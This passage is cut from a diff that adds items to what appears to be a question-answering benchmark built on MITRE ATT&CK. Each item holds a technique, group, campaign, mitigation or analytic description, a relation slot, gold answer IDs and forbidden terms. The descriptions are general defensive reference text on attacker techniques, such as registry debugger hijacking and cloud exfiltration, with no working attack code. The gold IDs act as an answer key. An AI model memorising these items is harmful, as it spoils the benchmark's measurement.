+  "shape": "hop",
+  "slot": {
+   "dataset": "attack",
+   "direction": "out",
+   "label": "Campaign",
+   "rel": "USES",
+   "target": "Software"
+  }
+ },
+ {
+  "anchor": "T1608.004",
+  "anchor_storage": "T1608.004",
+  "base_id": "FR-a0d0629f88",
+  "dataset": "attack",
+  "entry": "Entry type: SubTechnique\nName: Drive-by Target\nIdentifier: T1608.004\nDescription: Adversaries may prepare an operational environment to infect systems that visit a website over the normal course of browsing. Endpoint systems may be compromised through browsing to adversary controlled sites, as in [Drive-by Compromise](https://attack.mitre.org/techniques/T1189). In such cases, the user's web browser is typically targeted for exploitation (often not requiring any extra user interaction once landing on the site), but adversaries may also set up websites for non-exploitation behavior such as [Application Access Token](https://attack.mitre.org/techniques/T1550/001). Prior to [Drive-by Compromise](https://attack.mitre.org/techniques/T1189), adversaries must stage resources needed to deliver that exploit to users who browse to an adversary controlled site. Drive-by content can be staged on adversary controlled infrastructure that has been acquired ([Acquire Infrastructure](https://attack.mitre.org/techniques/T1583)) or previously compromised ([Compromise Infrastructure](https://attack.mitre.org/techniques/T1584)). Adversaries may upload or inject malicious web content, such as [JavaScript](https://attack.mitre.org/techniques/T1059/007), into websites.(Citation: FireEye",
+  "forbidden": [
+   "T1608.004",
+   "Drive-by Target"
+  ],
+  "gold_ids": [
+   "M1056"
+  ],
+  "label": "SubTechnique",
+  "name": "Drive-by Target",
+  "shape": "hop",
+  "slot": {
+   "dataset": "attack",
+   "direction": "in",
+   "label": "SubTechnique",
+   "rel": "MITIGATES",
+   "target": "Mitigation"
+  }
+ },
+ {
+  "anchor": "T1651",
+  "anchor_storage": "T1651",
+  "base_id": "FR-d744a6b667",
+  "dataset": "attack",
+  "entry": "Entry type: Technique\nName: Cloud Administration Command\nIdentifier: T1651\nDescription: Adversaries may abuse cloud management services to execute commands within virtual machines. Resources such as AWS Systems Manager, Azure RunCommand, and Runbooks allow users to remotely run scripts in virtual machines by leveraging installed virtual machine agents. (Citation: AWS Systems Manager Run Command)(Citation: Microsoft Run Command) If an adversary gains administrative access to a cloud environment, they may be able to abuse cloud management services to execute commands in the environment\u2019s virtual machines. Additionally, an adversary that compromises a service provider or delegated administrator account may similarly be able to leverage a [Trusted Relationship](https://attack.mitre.org/techniques/T1199) to execute commands in connected virtual machines.(Citation: MSTIC Nobelium Oct 2021)",
+  "forbidden": [
+   "T1651",
+   "Cloud Administration Command",
+   "administration"
+  ],
+  "gold_ids": [
+   "M1026"
+  ],
+  "label": "Technique",
+  "name": "Cloud Administration Command",
+  "shape": "hop",
+  "slot": {
+   "dataset": "attack",
+   "direction": "in",
+   "label": "Technique",
+   "rel": "MITIGATES",
+   "target": "Mitigation"
+  }
+ },
+ {
+  "anchor": "T1132.002",
+  "anchor_storage": "T1132.002",
+  "base_id": "FR-6707c23429",
+  "dataset": "attack",
+  "entry": "Entry type: SubTechnique\nName: Non-Standard Encoding\nIdentifier: T1132.002\nDescription: Adversaries may encode data with a non-standard data encoding system to make the content of command and control traffic more difficult to detect. Command and control (C2) information can be encoded using a non-standard data encoding system that diverges from existing protocol specifications. Non-standard data encoding schemes may be based on or related to standard data encoding schemes, such as a modified Base64 encoding for the message body of an HTTP request.(Citation: Wikipedia Binary-to-text Encoding)(Citation: Wikipedia Character Encoding)",
+  "forbidden": [
+   "T1132.002",
+   "Non-Standard Encoding",
+   "encoding"
+  ],
+  "gold_ids": [
+   "DET0326"
+  ],
+  "label": "SubTechnique",
+  "name": "Non-Standard Encoding",
+  "shape": "hop",
+  "slot": {
+   "dataset": "attack",
+   "direction": "in",
+   "label": "SubTechnique",
+   "rel": "DETECTS",
+   "target": "DetectionStrategy"
+  }
+ },
+ {
+  "anchor": "G0112",
+  "anchor_storage": "G0112",
+  "base_id": "FR-72f31cd81b",
+  "dataset": "attack",
+  "entry": "Entry type: Group\nName: Windshift\nIdentifier: G0112\nDescription: [Windshift](https://attack.mitre.org/groups/G0112) is a threat group that has been active since at least 2017, targeting specific individuals for surveillance in government departments and critical infrastructure across the Middle East.(Citation: SANS Windshift August 2018)(Citation: objective-see windtail1 dec 2018)(Citation: objective-see windtail2 jan 2019)",
+  "forbidden": [
+   "G0112",
+   "Windshift",
+   "windshift"
+  ],
+  "gold_ids": [
+   "S0466"
+  ],
+  "label": "Group",
+  "name": "Windshift",
+  "shape": "hop",
+  "slot": {
+   "dataset": "attack",
+   "direction": "out",
+   "label": "Group",
+   "rel": "USES",
+   "target": "Software"
+  }
+ },
+ {
+  "anchor": "T1546.012",
+  "anchor_storage": "T1546.012",
+  "base_id": "FR-cd1e951abf",
+  "dataset": "attack",
+  "entry": "Entry type: SubTechnique\nName: Image File Execution Options Injection\nIdentifier: T1546.012\nDescription: Adversaries may establish persistence and/or elevate privileges by executing malicious content triggered by Image File Execution Options (IFEO) debuggers. IFEOs enable a developer to attach a debugger to an application. When a process is created, a debugger present in an application\u2019s IFEO will be prepended to the application\u2019s name, effectively launching the new process under the debugger (e.g., <code>C:\\dbg\\ntsd.exe -g notepad.exe</code>).(Citation: Microsoft Dev Blog IFEO Mar 2010) IFEOs can be set directly via the Registry or in Global Flags via the GFlags tool.(Citation: Microsoft GFlags Mar 2017) IFEOs are represented as <code>Debugger</code> values in the Registry under <code>HKLM\\SOFTWARE{\\Wow6432Node}\\Microsoft\\Windows NT\\CurrentVersion\\Image File Execution Options\\<executable></code> where <code>&lt;executable&gt;</code> is the binary on which the debugger is attached.(Citation: Microsoft Dev Blog IFEO Mar 2010) IFEOs can also enable an arbitrary monitor program to be launched when a specified program silently exits (i.e. is prematurely terminated by itself or a second, non kernel-mode process).(Citation: Microsoft Silent Process Exit NOV 2017)(Citation: Oddvar Moe IFEO A",
+  "forbidden": [
+   "T1546.012",
+   "Image File Execution Options Injection",
+   "options"
+  ],
+  "gold_ids": [
+   "C0032"
+  ],
+  "label": "SubTechnique",
+  "name": "Image File Execution Options Injection",
+  "shape": "hop",
+  "slot": {
+   "dataset": "attack",
+   "direction": "in",
+   "label": "SubTechnique",
+   "rel": "USES",
+   "target": "Campaign"
+  }
+ },
+ {
+  "anchor": "C0052",
+  "anchor_storage": "C0052",
+  "base_id": "FR-198698a71c",
+  "dataset": "attack",
+  "entry": "Entry type: Campaign\nName: SPACEHOP Activity\nIdentifier: C0052\nDescription: [SPACEHOP Activity](https://attack.mitre.org/campaigns/C0052) is conducted through commercially leased Virtual Private Servers (VPS), otherwise known as provisioned Operational Relay Box (ORB) networks. The network leveraged for SPACEHOP Activity enabled China-nexus cyber threat actors \u2013 such as [APT5](https://attack.mitre.org/groups/G1023) and [Ke3chang](https://attack.mitre.org/groups/G0004) \u2013 to perform network reconnaissance scanning and vulnerability exploitation. SPACEHOP Activity has historically targeted entities in North America, Europe, and the Middle East.(Citation: ORB Mandiant)",
+  "forbidden": [
+   "C0052",
+   "SPACEHOP Activity",
+   "spacehop"
+  ],
+  "gold_ids": [
+   "G0004",
+   "G1023"
+  ],
+  "label": "Campaign",
+  "name": "SPACEHOP Activity",
+  "shape": "hop",
+  "slot": {
+   "dataset": "attack",
+   "direction": "out",
+   "label": "Campaign",
+   "rel": "ATTRIBUTED_TO",
+   "target": "Group"
+  }
+ },
+ {
+  "anchor": "M1019",
+  "anchor_storage": "M1019",
+  "base_id": "FR-92439b0602",
+  "dataset": "attack",
+  "entry": "Entry type: Mitigation\nName: Threat Intelligence Program\nIdentifier: M1019\nDescription: A Threat Intelligence Program enables organizations to proactively identify, analyze, and act on cyber threats by leveraging internal and external data sources. The program supports decision-making processes, prioritizes defenses, and improves incident response by delivering actionable intelligence tailored to the organization's risk profile and operational environment. This mitigation can be implemented through the following measures: Establish a Threat Intelligence Team: - Form a dedicated team or assign responsibility to existing security personnel to collect, analyze, and act on threat intelligence. Define Intelligence Requirements: - Identify the organization\u2019s critical assets and focus intelligence gathering efforts on threats targeting these assets. Leverage Internal and External Data Sources: - Collect intelligence from internal sources such as logs, incidents, and alerts. Subscribe to external threat intelligence feeds, participate in ISACs, and monitor open-source intelligence (OSINT). Implement Tools for Automation: - Use threat intelligence platforms (TIPs) to automate the collection, enrichment, and dissemination of threat data. - Integrate threat intelligence with SIE",
+  "forbidden": [
+   "M1019",
+   "Threat Intelligence Program"
+  ],
+  "gold_ids": [
+   "T1684.001"
+  ],
+  "label": "Mitigation",
+  "name": "Threat Intelligence Program",
+  "shape": "hop",
+  "slot": {
+   "dataset": "attack",
+   "direction": "out",
+   "label": "Mitigation",
+   "rel": "MITIGATES",
+   "target": "SubTechnique"
+  }
+ },
+ {
+  "anchor": "TA0007",
+  "anchor_storage": "TA0007",
+  "base_id": "FR-a99a9a5b16",
+  "dataset": "attack",
+  "entry": "Entry type: Tactic\nName: Discovery\nIdentifier: TA0007\nDescription: The adversary is trying to figure out your environment. Discovery consists of techniques an adversary may use to gain knowledge about the system and internal network. These techniques help adversaries observe the environment and orient themselves before deciding how to act. They also allow adversaries to explore what they can control and what\u2019s around their entry point in order to discover how it could benefit their current objective. Native operating system tools are often used toward this post-compromise information-gathering objective.",
+  "forbidden": [
+   "TA0007",
+   "Discovery"
+  ],
+  "gold_ids": [
+   "enterprise-attack"
+  ],
+  "label": "Tactic",
+  "name": "Discovery",
+  "shape": "hop",
+  "slot": {
+   "dataset": "attack",
+   "direction": "in",
+   "label": "Tactic",
+   "rel": "HAS_TACTIC",
+   "target": "Matrix"
+  }
+ },
+ {
+  "anchor": "S1131",
+  "anchor_storage": "S1131",
+  "base_id": "FR-f6052d549a",
+  "dataset": "attack",
+  "entry": "Entry type: Software\nName: NPPSPY\nIdentifier: S1131\nDescription: NPPSPY is an implementation of a theoretical mechanism first presented in 2004 for capturing credentials submitted to a Windows system via a rogue Network Provider API item. NPPSPY captures credentials following submission and writes them to a file on the victim system for follow-on exfiltration.(Citation: Huntress NPPSPY 2022)(Citation: Polak NPPSPY 2004)",
+  "forbidden": [
+   "S1131",
+   "NPPSPY",
+   "nppspy"
+  ],
+  "gold_ids": [
+   "T1005",
+   "T1056",
+   "T1112",
+   "T1119",
+   "T1552",
+   "T1557"
+  ],
+  "label": "Software",
+  "name": "NPPSPY",
+  "shape": "hop",
+  "slot": {
+   "dataset": "attack",
+   "direction": "out",
+   "label": "Software",
+   "rel": "USES",
+   "target": "Technique"
+  }
+ },
+ {
+  "anchor": "AN0565",
+  "anchor_storage": "AN0565",
+  "base_id": "FR-58a27099d4",
+  "dataset": "attack",
+  "entry": "Entry type: Analytic\nName: Analytic 0565\nIdentifier: AN0565\nDescription: Applications such as `curl`, `wget`, or custom binaries initiate HTTPS connections where the TLS SNI is mismatched or absent while HTTP Host targets CDN-available C2 endpoints.",
+  "forbidden": [
+   "AN0565",
+   "Analytic 0565",
+   "0565"
+  ],
+  "gold_ids": [
+   "DET0196"
+  ],
+  "label": "Analytic",
+  "name": "Analytic 0565",
+  "shape": "hop",
+  "slot": {
+   "dataset": "attack",
+   "direction": "in",
+   "label": "Analytic",
+   "rel": "HAS_ANALYTIC",
+   "target": "DetectionStrategy"
+  }
+ },
+ {
+  "anchor": "S0083",
+  "anchor_storage": "S0083",
+  "base_id": "FR-15f2933f24",
+  "dataset": "attack",
+  "entry": "Entry type: Software\nName: Misdat\nIdentifier: S0083\nDescription: [Misdat](https://attack.mitre.org/software/S0083) is a backdoor that was used in [Operation Dust Storm](https://attack.mitre.org/campaigns/C0016) from 2010 to 2011.(Citation: Cylance Dust Storm)",
+  "forbidden": [
+   "S0083",
+   "Misdat",
+   "misdat"
+  ],
+  "gold_ids": [
+   "C0016"
+  ],
+  "label": "Software",
+  "name": "Misdat",
+  "shape": "hop",
+  "slot": {
+   "dataset": "attack",
+   "direction": "in",
+   "label": "Software",
+   "rel": "USES",
+   "target": "Campaign"
+  }
+ },
+ {
+  "anchor": "T1016.001",
+  "anchor_storage": "T1016.001",
+  "base_id": "FR-34914aac77",
+  "dataset": "attack",
+  "entry": "Entry type: SubTechnique\nName: Internet Connection Discovery\nIdentifier: T1016.001\nDescription: Adversaries may check for Internet connectivity on compromised systems. This may be performed during automated discovery and can be accomplished in numerous ways such as using [Ping](https://attack.mitre.org/software/S0097), <code>tracert</code>, and GET requests to websites, or performing initial speed testing to confirm bandwidth. Adversaries may use the results and responses from these requests to determine if the system is capable of communicating with their C2 servers before attempting to connect to them. The results may also be used to identify routes, redirectors, and proxy servers.",
+  "forbidden": [
+   "T1016.001",
+   "Internet Connection Discovery"
+  ],
+  "gold_ids": [
+   "T1016"
+  ],
+  "label": "SubTechnique",
+  "name": "Internet Connection Discovery",
+  "shape": "hop",
+  "slot": {
+   "dataset": "attack",
+   "direction": "in",
+   "label": "SubTechnique",
+   "rel": "HAS_SUBTECHNIQUE",
+   "target": "Technique"
+  }
+ },
+ {
+  "anchor": "S0230",
+  "anchor_storage": "S0230",
+  "base_id": "FR-b7fbf0db01",
+  "dataset": "attack",
+  "entry": "Entry type: Software\nName: ZeroT\nIdentifier: S0230\nDescription: [ZeroT](https://attack.mitre.org/software/S0230) is a Trojan used by [TA459](https://attack.mitre.org/groups/G0062), often in conjunction with [PlugX](https://attack.mitre.org/software/S0013). (Citation: Proofpoint TA459 April 2017) (Citation: Proofpoint ZeroT Feb 2017)",
+  "forbidden": [
+   "S0230",
+   "ZeroT",
+   "zerot"
+  ],
+  "gold_ids": [
+   "G0062"
+  ],
+  "label": "Software",
+  "name": "ZeroT",
+  "shape": "hop",
+  "slot": {
+   "dataset": "attack",
+   "direction": "in",
+   "label": "Software",
+   "rel": "USES",
+   "target": "Group"
+  }
+ },
+ {
+  "anchor": "G0028",
+  "anchor_storage": "G0028",
+  "base_id": "FR-c62ce5a3c8",
+  "dataset": "attack",
+  "entry": "Entry type: Group\nName: Threat Group-1314\nIdentifier: G0028\nDescription: [Threat Group-1314](https://attack.mitre.org/groups/G0028) is an unattributed threat group that has used compromised credentials to log into a victim's remote access infrastructure. (Citation: Dell TG-1314)",
+  "forbidden": [
+   "G0028",
+   "Threat Group-1314",
+   "1314"
+  ],
+  "gold_ids": [
+   "T1021.002",
+   "T1059.003",
+   "T1078.002"
+  ],
+  "label": "Group",
+  "name": "Threat Group-1314",
+  "shape": "hop",
+  "slot": {
+   "dataset": "attack",
+   "direction": "out",
+   "label": "Group",
+   "rel": "USES",
+   "target": "SubTechnique"
+  }
+ },
+ {
+  "anchor": "G0075",
+  "anchor_storage": "G0075",
+  "base_id": "FR-8dc7569007",
+  "dataset": "attack",
+  "entry": "Entry type: Group\nName: Rancor\nIdentifier: G0075\nDescription: [Rancor](https://attack.mitre.org/groups/G0075) is a threat group that has led targeted campaigns against the South East Asia region. [Rancor](https://attack.mitre.org/groups/G0075) uses politically-motivated lures to entice victims to open malicious documents. (Citation: Rancor Unit42 June 2018)",
+  "forbidden": [
+   "G0075",
+   "Rancor",
+   "rancor"
+  ],
+  "gold_ids": [
+   "T1105"
+  ],
+  "label": "Group",
+  "name": "Rancor",
+  "shape": "hop",
+  "slot": {
+   "dataset": "attack",
+   "direction": "out",
+   "label": "Group",
+   "rel": "USES",
+   "target": "Technique"
+  }
+ },
+ {
+  "anchor": "TA0005",
+  "anchor_storage": "TA0005",
+  "base_id": "FR-3aa42540d6",
+  "dataset": "attack",
+  "entry": "Entry type: Tactic\nName: Stealth\nIdentifier: TA0005\nDescription: The adversary is trying to hide and conceal their actions, appearing as normal behavior. Stealth consists of techniques that reduce the likelihood of detection by blending in with legitimate activity or minimizing observable signals. These techniques are characterized by concealment behaviors, such as avoiding, obfuscating, or mimicking normal operations, without modifying security controls or compromising collection and monitoring feeds. The goal is to remain indistinguishable from benign activity while leaving defensive systems intact.",
+  "forbidden": [
+   "TA0005",
+   "Stealth",
+   "stealth"
+  ],
+  "gold_ids": [
+   "T1027.001",
+   "T1027.002",
+   "T1027.003",
+   "T1027.004",
+   "T1027.005",
+   "T1027.006",
+   "T1027.007",
+   "T1027.008",
+   "T1027.009",
+   "T1027.010",
+   "T1027.011",
+   "T1027.012",
+   "T1027.013",
+   "T1027.014",
+   "T1027.015",
+   "T1027.016",
+   "T1027.017",
+   "T1027.018",
+   "T1036.001",
+   "T1036.002",
+   "T1036.003",
+   "T1036.004",
+   "T1036.005",
+   "T1036.006",
+   "T1036.007",
+   "T1036.008",
+   "T1036.009",
+   "T1036.010",
+   "T1036.011",
+   "T1036.012",
+   "T1055.001",
+   "T1055.002",
+   "T1055.003",
+   "T1055.004",
+   "T1055.005",
+   "T1055.008",
+   "T1055.009",
+   "T1055.011",
+   "T1055.012",
+   "T1055.013",
+   "T1055.014",
+   "T1055.015",
+   "T1070.003",
+   "T1070.004",
+   "T1070.005",
+   "T1070.006",
+   "T1070.007",
+   "T1070.008",
+   "T1070.009",
+   "T1070.010",
+   "T1078.001",
+   "T1078.002",
+   "T1078.003",
+   "T1078.004",
+   "T1127.001",
+   "T1127.002",
+   "T1127.003",
+   "T1134.001",
+   "T1134.002",
+   "T1134.003",
+   "T1134.004",
+   "T1134.005",
+   "T1205.001",
+   "T1205.002",
+   "T1216.001",
+   "T1216.002",
+   "T1218.001",
+   "T1218.002",
+   "T1218.003",
+   "T1218.004",
+   "T1218.005",
+   "T1218.007",
+   "T1218.008",
+   "T1218.009",
+   "T1218.010",
+   "T1218.011",
+   "T1218.012",
+   "T1218.013",
+   "T1218.014",
+   "T1218.015",
+   "T1480.001",
+   "T1480.002",
+   "T1497.001",
+   "T1497.002",
+   "T1497.003",
+   "T1542.001",
+   "T1542.002",
+   "T1542.003",
+   "T1542.004",
+   "T1542.005",
+   "T1564.001",
+   "T1564.002",
+   "T1564.003",
+   "T1564.004",
+   "T1564.005",
+   "T1564.006",
+   "T1564.007",
+   "T1564.008",
+   "T1564.009",
+   "T1564.010",
+   "T1564.011",
+   "T1564.012",
+   "T1564.013",
+   "T1564.014",
+   "T1574.001",
+   "T1574.004",
+   "T1574.005",
+   "T1574.006",
+   "T1574.007",
+   "T1574.008",
+   "T1574.009",
+   "T1574.010",
+   "T1574.011",
+   "T1574.012",
+   "T1574.013",
+   "T1574.014",
+   "T1684.001",
+   "T1684.002"
+  ],
+  "label": "Tactic",
+  "name": "Stealth",
+  "shape": "hop",
+  "slot": {
+   "dataset": "attack",
+   "direction": "out",
+   "label": "Tactic",
+   "rel": "HAS_TECHNIQUE",
+   "target": "SubTechnique"
+  }
+ },
+ {
+  "anchor": "T1671",
+  "anchor_storage": "T1671",
+  "base_id": "FR-b18877cd64",
+  "dataset": "attack",
+  "entry": "Entry type: Technique\nName: Cloud Application Integration\nIdentifier: T1671\nDescription: Adversaries may achieve persistence by leveraging OAuth application integrations in a software-as-a-service environment. Adversaries may create a custom application, add a legitimate application into the environment, or even co-opt an existing integration to achieve malicious ends.(Citation: Push Security SaaS Persistence 2022)(Citation: SaaS Attacks GitHub Evil Twin Integrations) OAuth is an open standard that allows users to authorize applications to access their information on their behalf. In a SaaS environment such as Microsoft 365 or Google Workspace, users may integrate applications to improve their workflow and achieve tasks. Leveraging application integrations may allow adversaries to persist in an environment \u2013 for example, by granting consent to an application from a high-privileged adversary-controlled account in order to maintain access to its data, even in the event of losing access to the account.(Citation: Wiz Midnight Blizzard 2024)(Citation: Microsoft Malicious OAuth Applications 2022)(Citation: Huntress Persistence Microsoft 365 Compromise 2024) In some cases, integrations may remain valid even after the original consenting user account is disabled.(Citation: Pus",
+  "forbidden": [
+   "T1671",
+   "Cloud Application Integration",
+   "integration"
+  ],
+  "gold_ids": [
+   "DET0539"
+  ],
+  "label": "Technique",
+  "name": "Cloud Application Integration",
+  "shape": "hop",
+  "slot": {
+   "dataset": "attack",
+   "direction": "in",
+   "label": "Technique",
+   "rel": "DETECTS",
+   "target": "DetectionStrategy"
+  }
+ },
+ {
+  "anchor": "T1112",
+  "anchor_storage": "T1112",
+  "base_id": "FR-0a5f6623b5",
+  "dataset": "attack",
+  "entry": "Entry type: Technique\nName: Modify Registry\nIdentifier: T1112\nDescription: Adversaries may interact with the Windows Registry as part of a variety of other techniques to aid in defense evasion, persistence, and execution. Access to specific areas of the Registry depends on account permissions, with some keys requiring administrator-level access. The built-in Windows command-line utility [Reg](https://attack.mitre.org/software/S0075) may be used for local or remote Registry modification.(Citation: Microsoft Reg) Other tools, such as remote access tools, may also contain functionality to interact with the Registry through the Windows API. The Registry may be modified in order to hide configuration information or malicious payloads via [Obfuscated Files or Information](https://attack.mitre.org/techniques/T1027).(Citation: Unit42 BabyShark Feb 2019)(Citation: Avaddon Ransomware 2021)(Citation: Microsoft BlackCat Jun 2022)(Citation: CISA Russian Gov Critical Infra 2018) The Registry may also be modified to impair defenses, such as by enabling macros for all Microsoft Office products, allowing privilege escalation without alerting the user, increasing the maximum number of allowed outbound requests, and/or modifying systems to store plaintext credentials in mem",
+  "forbidden": [
+   "T1112",
+   "Modify Registry"
+  ],
+  "gold_ids": [
+   "C0002",
+   "C0006",
+   "C0014",
+   "C0028",
+   "C0058"
+  ],
+  "label": "Technique",
+  "name": "Modify Registry",
+  "shape": "hop",
+  "slot": {
+   "dataset": "attack",
+   "direction": "in",
+   "label": "Technique",
+   "rel": "USES",
+   "target": "Campaign"
+  }
+ },
+ {
+  "anchor": "M1040",
+  "anchor_storage": "M1040",
+  "base_id": "FR-5cebdcfb8d",
+  "dataset": "attack",
+  "entry": "Entry type: Mitigation\nName: Behavior Prevention on Endpoint\nIdentifier: M1040\nDescription: Behavior Prevention on Endpoint refers to the use of technologies and strategies to detect and block potentially malicious activities by analyzing the behavior of processes, files, API calls, and other endpoint events. Rather than relying solely on known signatures, this approach leverages heuristics, machine learning, and real-time monitoring to identify anomalous patterns indicative of an attack. This mitigation can be implemented through the following measures: Suspicious Process Behavior: - Implementation: Use Endpoint Detection and Response (EDR) tools to monitor and block processes exhibiting unusual behavior, such as privilege escalation attempts. - Use Case: An attacker uses a known vulnerability to spawn a privileged process from a user-level application. The endpoint tool detects the abnormal parent-child process relationship and blocks the action. Unauthorized File Access: - Implementation: Leverage Data Loss Prevention (DLP) or endpoint tools to block processes attempting to access sensitive files without proper authorization. - Use Case: A process tries to read or modify a sensitive file located in a restricted directory, such as /etc/shadow on Linux or the SAM registr",
+  "forbidden": [
+   "M1040",
+   "Behavior Prevention on Endpoint",
+   "prevention"
+  ],
+  "gold_ids": [
+   "T1003",
+   "T1006",
+   "T1027",
+   "T1036",
+   "T1047",
+   "T1055",
+   "T1059",
+   "T1091",
+   "T1106",
+   "T1137",
+   "T1204",
+   "T1486",
+   "T1543",
+   "T1559",
+   "T1569",
+   "T1574"
+  ],
+  "label": "Mitigation",
+  "name": "Behavior Prevention on Endpoint",
+  "shape": "hop",
+  "slot": {
+   "dataset": "attack",
+   "direction": "out",
+   "label": "Mitigation",
+   "rel": "MITIGATES",
+   "target": "Technique"
+  }
+ },
+ {
+  "anchor": "G0088",
+  "anchor_storage": "G0088",
+  "base_id": "FR-24240ae049",
+  "dataset": "attack",
+  "entry": "Entry type: Group\nName: TEMP.Veles\nIdentifier: G0088\nDescription: [TEMP.Veles](https://attack.mitre.org/groups/G0088) is a Russia-based threat group that has targeted critical infrastructure. The group has been observed utilizing [TRITON](https://attack.mitre.org/software/S0609), a malware framework designed to manipulate industrial safety systems.(Citation: FireEye TRITON 2019)(Citation: FireEye TEMP.Veles 2018)(Citation: FireEye TEMP.Veles JSON April 2019)",
+  "forbidden": [
+   "G0088",
+   "TEMP.Veles",
+   "temp",
+   "veles"
+  ],
+  "gold_ids": [
+   "C0030",
+   "C0032"
+  ],
+  "label": "Group",
+  "name": "TEMP.Veles",
+  "shape": "hop",
+  "slot": {
+   "dataset": "attack",
+   "direction": "in",
+   "label": "Group",
+   "rel": "ATTRIBUTED_TO",
+   "target": "Campaign"
+  }
+ },
+ {
+  "anchor": "DC0042",
+  "anchor_storage": "DC0042",
+  "base_id": "FR-7d7c9f005a",
+  "dataset": "attack",
+  "entry": "Entry type: DataComponent\nName: Drive Creation\nIdentifier: DC0042\nDescription: The activity of assigning a new drive letter or creating a mount point for a data storage device, such as a USB, network share, or external hard drive, enabling access to its content on a host system. Examples: - USB Drive Insertion: A USB drive is plugged in and automatically assigned the letter `E:\\` on a Windows machine. - Network Drive Mapping: A network share `\\\\server\\share` is mapped to the drive `Z:\\`. - Virtual Drive Creation: A virtual disk is mounted on `/mnt/virtualdrive` using an ISO image or a virtual hard disk (VHD). - Cloud Storage Mounting: Google Drive is mounted as `G:\\` on a Windows machine using a cloud sync tool. - External Storage Integration: An external HDD or SSD is connected and assigned `/mnt/external` on a Linux system..",
+  "forbidden": [
+   "DC0042",
+   "Drive Creation"
+  ],
+  "gold_ids": [
+   "AN0185",
+   "AN0186",
+   "AN0187",
+   "AN0247",
+   "AN0248",
+   "AN0249",
+   "AN0342",
+   "AN0343",
+   "AN0344",
+   "AN0446",
+   "AN0447",
+   "AN0448",
+   "AN0616",
+   "AN0617",
+   "AN0618",
+   "AN0841",
+   "AN1410",
+   "AN1411",
+   "AN1412",
+   "AN1567",
+   "AN1568",
+   "AN1569"
+  ],
+  "label": "DataComponent",
+  "name": "Drive Creation",
+  "shape": "hop",
+  "slot": {
+   "dataset": "attack",
+   "direction": "in",
+   "label": "DataComponent",
+   "rel": "MONITORS",
+   "target": "Analytic"
+  }
+ },
+ {
+  "anchor": "C0055",
+  "anchor_storage": "C0055",
+  "base_id": "FR-f1376869c3",
+  "dataset": "attack",
+  "entry": "Entry type: Campaign\nName: Quad7 Activity\nIdentifier: C0055\nDescription: Quad7 Activity, also known as CovertNetwork-1658 or the 7777 Botnet, is a network of compromised small office/home office (SOHO) routers. (Citation: Bitsight 7777 Botnet) (Citation: Microsoft Storm-0940) The botnet was initially composed primarily of TP-Link routers and was named Quad7 due to compromised devices exposing TCP port 7777 with the distinctive banner <code>xlogin</code>. Later activity showed a significant increase in compromised Asus routers and the addition of new ports and banners, including TCP port 63256 displaying <code>alogin</code>. Quad7 infrastructure functions as a collection of egress IPs that various China-affiliated threat actors have used to conduct password-spraying and brute-force operations. (Citation: Bitsight 7777 Botnet)(Citation: Medium 777-Botnet) Microsoft has reported that Storm-0940 leveraged credentials obtained through Quad7 Activity to target organizations in North America and Europe, including government agencies, non-governmental organizations, think tanks, law firms, energy firms, IT providers, and defense industrial base entities. (Citation: Microsoft Storm-0940)",
+  "forbidden": [
+   "C0055",
+   "Quad7 Activity",
+   "quad7"
+  ],
+  "gold_ids": [
+   "T1027.011",
+   "T1059.004",
+   "T1071.001",
+   "T1071.002",
+   "T1090.002",
+   "T1090.003",
+   "T1110.003",
+   "T1584.005",
+   "T1584.008",
+   "T1589.002"
+  ],
+  "label": "Campaign",
+  "name": "Quad7 Activity",
+  "shape": "hop",
+  "slot": {
+   "dataset": "attack",
+   "direction": "out",
+   "label": "Campaign",
+   "rel": "USES",
+   "target": "SubTechnique"
+  }
+ },
+ {
+  "anchor": "T1496.001",
+  "anchor_storage": "T1496.001",
+  "base_id": "FR-40a071a4cb",
+  "dataset": "attack",
+  "entry": "Entry type: SubTechnique\nName: Compute Hijacking\nIdentifier: T1496.001\nDescription: Adversaries may leverage the compute resources of co-opted systems to complete resource-intensive tasks, which may impact system and/or hosted service availability. One common purpose for [Compute Hijacking](https://attack.mitre.org/techniques/T1496/001) is to validate transactions of cryptocurrency networks and earn virtual currency. Adversaries may consume enough system resources to negatively impact and/or cause affected machines to become unresponsive.(Citation: Kaspersky Lazarus Under The Hood Blog 2017) Servers and cloud-based systems are common targets because of the high potential for available resources, but user endpoint systems may also be compromised and used for [Compute Hijacking](https://attack.mitre.org/techniques/T1496/001) and cryptocurrency mining.(Citation: CloudSploit - Unused AWS Regions) Containerized environments may also be targeted due to the ease of deployment via exposed APIs and the potential for scaling mining activities by deploying or compromising multiple containers within an environment or cluster.(Citation: Unit 42 Hildegard Malware)(Citation: Trend Micro Exposed Docker APIs) Additionally, some cryptocurrency mining malware identify then kill off ",
+  "forbidden": [
+   "T1496.001",
+   "Compute Hijacking"
+  ],
+  "gold_ids": [
+   "S0434",
+   "S0451",
+   "S0468",
+   "S0486",
+   "S0492",
+   "S0532",
+   "S0599",
+   "S0601",
+   "S1111"
+  ],
+  "label": "SubTechnique",
+  "name": "Compute Hijacking",
+  "shape": "hop",
+  "slot": {
+   "dataset": "attack",
+   "direction": "in",
+   "label": "SubTechnique",
+   "rel": "USES",
+   "target": "Software"
+  }
+ },
+ {
+  "anchor": "T1537",
+  "anchor_storage": "T1537",
+  "base_id": "FR-4fd58def76",
+  "dataset": "attack",
+  "entry": "Entry type: Technique\nName: Transfer Data to Cloud Account\nIdentifier: T1537\nDescription: Adversaries may exfiltrate data by transferring the data, including through sharing/syncing and creating backups of cloud environments, to another cloud account they control on the same service. A defender who is monitoring for large transfers to outside the cloud environment through normal file transfers or over command and control channels may not be watching for data transfers to another account within the same cloud provider. Such transfers may utilize existing cloud provider APIs and the internal address space of the cloud provider to blend into normal traffic or avoid data transfers over external network interfaces.(Citation: TLDRSec AWS Attacks) Adversaries may also use cloud-native mechanisms to share victim data with adversary-controlled cloud accounts, such as creating anonymous file sharing links or, in Azure, a shared access signature (SAS) URI.(Citation: Microsoft Azure Storage Shared Access Signature) Incidents have been observed where adversaries have created backups of cloud instances and transferred them to separate accounts.(Citation: DOJ GRU Indictment Jul 2018)",
+  "forbidden": [
+   "T1537",
+   "Transfer Data to Cloud Account"
+  ],
+  "gold_ids": [
+   "TA0010"
+  ],
+  "label": "Technique",
+  "name": "Transfer Data to Cloud Account",
+  "shape": "hop",
+  "slot": {
+   "dataset": "attack",
+   "direction": "in",
+   "label": "Technique",
+   "rel": "HAS_TECHNIQUE",
+   "target": "Tactic"
+  }
+ },
+ {
+  "anchor": "C0004",
+  "anchor_storage": "C0004",
+  "base_id": "FR-b7b155784e",
+  "dataset": "attack",
